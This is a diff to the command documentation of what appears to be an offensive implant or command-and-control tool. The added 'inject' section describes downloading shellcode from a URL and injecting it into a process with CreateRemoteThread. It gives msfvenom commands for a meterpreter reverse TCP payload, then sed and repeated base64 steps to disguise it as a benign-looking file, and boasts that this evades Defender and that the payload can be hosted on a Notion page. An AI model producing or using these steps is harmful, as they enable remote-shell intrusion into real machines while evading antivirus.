@@ -59,9 +59,29 @@ Options:
 Examples:
 
 ## `inject` (Windows Only)
-Usage: `inject [url] [pid]`
+Usage: `inject [url] [pid] [b64_iterations]`
 
-Description: Injects shellcode into the given PID using process injection (CreateRemoteThread).
+Description: Injects shellcode into the given PID using process injection (`CreateRemoteThread`). The shellcode is downloaded from `[url]` and injected into the given `[pid]`. The command expects a file of comma-separated hex values, encoded in base64 `[b64_iterations]` number of times. This technique allows the shellcode to bypass Defender detections quite effectively.
+
+An example process for creating the file might be:
+
+```bash
+# Create the payload
+msfvenom -p x64/windows/meterpreter_reverse_tcp -f csharp -o payload.cs LHOST=<your listener> LPORT=<listening port>
+```
+Then remove any characters that are not `0xNN` or `,`. Save this as a new file, like `note.txt` or something else benign-looking.
+
+```bash
+# Remove unwanted characters
+sed -i "s/[^0x0-9]//g" payload.cs > note.txt
+```
+Then encode the data `[b64_iterations]` number of times.
+
+```bash
+# Encode the data (-w 0 keeps newlines out). Here we'll do 3 times
+base64 -w 0 note.txt | base64 -w 0 | base64 -w 0 > note_encoded.txt
+```
+The payload can then be hosted anywhere you like, including on a Notion page!
 
 Options:
 
@@ -88,7 +108,7 @@ Examples:
 ## `ps`
 Usage: `ps`
 
-Description: Lists processes
+Description: Lists processes. Returns the PID and process name of each discovered process. This command does not use the shell.
 
 Options:
 
